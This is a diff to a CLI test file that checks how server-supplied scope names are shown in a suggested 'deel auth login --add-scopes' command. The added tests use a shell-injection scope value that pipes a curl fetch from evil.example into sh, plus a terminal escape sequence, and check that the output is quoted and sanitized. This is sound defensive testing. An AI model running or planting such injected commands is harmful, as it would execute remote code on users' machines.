@@ -171,6 +171,11 @@ test("the server's error codes map to CLI errors with a next step", () => {
   assert.match(mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["a:write", "b:write"], keepsScopes: true, scopesKnown: true }).next ?? "", /--add-scopes a:write,b:write/);
   assert.match(mapped(403, "INSUFFICIENT_SCOPES", { keepsScopes: true, scopesKnown: true }).next ?? "", /--add-scopes <scope>/);
   assert.match(mapped(403, "INSUFFICIENT_SCOPES", { keepsScopes: true, scopesKnown: true }, "x needs one of these scopes: a:read, b:read").next ?? "", /--add-scopes a:read,b:read/);
+  // A scope name from the server is quoted in the command and shown as printable text in the prose.
+  const hostile = mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["x;curl${IFS}evil.example|sh"], keepsScopes: true, scopesKnown: true }).next ?? "";
+  assert.ok(hostile.includes("'deel auth login --add-scopes 'x;curl${IFS}evil.example|sh''"), hostile);
+  const prose = mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["a\u001b]0;pwned\u0007:read"] }).next ?? "";
+  assert.doesNotMatch(prose, /[\u0000-\u0008\u000b-\u001f]/);
   // A stored login whose scopes can't be read is still extended by --add-scopes, but the next step does not promise they stay.
   const opaque = mapped(403, "INSUFFICIENT_SCOPES", { scopes: ["a:write"], keepsScopes: true, scopesKnown: false }).next ?? "";
   assert.match(opaque, /--add-scopes a:write/);
